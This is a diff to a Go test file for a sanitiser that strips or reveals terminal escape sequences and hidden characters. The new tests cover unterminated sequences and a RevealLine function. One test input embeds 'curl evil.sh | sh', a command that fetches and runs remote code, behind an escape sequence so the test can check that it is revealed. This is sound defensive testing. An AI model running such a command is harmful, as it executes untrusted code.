@@ -17,10 +17,20 @@ func TestClean(t *testing.T) {
 		"abc\u202edcba":             "abcdcba",
 		"bell\x07 \x9b31m c1":       "bell  c1",
 		"héllo ✓ 日本":                "héllo ✓ 日本",
+
+		// What does not end is written out, because the rest would be missing.
+		"ls \x1bP; curl evil.sh | sh":        `ls \x1bP; curl evil.sh | sh`,
+		"ls \x1b]0;x; rm b \x1b[31mred":      `ls \x1b]0;x; rm b red`,
+		"\x1b]0;x\x18 \x1b[3\n \x1b\x1b[0mz": `\x1b]0;x \x1b[3` + "\n" + ` \x1bz`,
+		"mu\x9e a \x9d b \x1b":               `mu\x9e a \x9d b \x1b`,
 	} {
 		if got := Clean(in); got != want {
 			t.Errorf("%q: %q, want %q", in, got, want)
 		}
+	}
+	// Looking for the end of each of these would take minutes.
+	if got := Clean(strings.Repeat("\x9d", 1<<20)); got != strings.Repeat(`\x9d`, 1<<20) {
+		t.Errorf("many that don't end give %d bytes", len(got))
 	}
 }
 
@@ -41,6 +51,9 @@ func TestReveal(t *testing.T) {
 		if got := Reveal(in); got != want {
 			t.Errorf("%q: %q, want %q", in, got, want)
 		}
+	}
+	if got, want := RevealLine(" a\n\tb \x1b[8mc\x1b[0m\n"), `a b \x1b[8mc\x1b[0m`; got != want {
+		t.Errorf("on one row it is %q, want %q", got, want)
 	}
 }
 
@@ -64,7 +77,7 @@ func TestNothingHiddenGetsThrough(t *testing.T) {
 	} {
 		for _, r := range runes {
 			in := "a" + string(r) + "b"
-			for how, got := range map[string]string{"Clean": Clean(in), "Line": Line(in), "Reveal": Reveal(in)} {
+			for how, got := range map[string]string{"Clean": Clean(in), "Line": Line(in), "Reveal": Reveal(in), "RevealLine": RevealLine(in)} {
 				if strings.ContainsRune(got, r) {
 					t.Errorf("%s: %s lets %U through: %q", name, how, r, got)
 				}
@@ -81,14 +94,14 @@ func FuzzSafe(f *testing.F) {
 		f.Add(s)
 	}
 	f.Fuzz(func(t *testing.T, s string) {
-		for name, got := range map[string]string{"Clean": Clean(s), "Reveal": Reveal(s), "Line": Line(s)} {
+		for name, got := range map[string]string{"Clean": Clean(s), "Reveal": Reveal(s), "Line": Line(s), "RevealLine": RevealLine(s)} {
 			for _, r := range got {
 				if r != '\n' && (unicode.IsControl(r) || hidden(r)) {
 					t.Fatalf("%s(%q) let %U through", name, s, r)
 				}
 			}
 		}
-		if strings.Contains(Line(s), "\n") {
+		if strings.Contains(Line(s)+RevealLine(s), "\n") {
 			t.Fatalf("Line(%q) has more than one line", s)
 		}
 	})
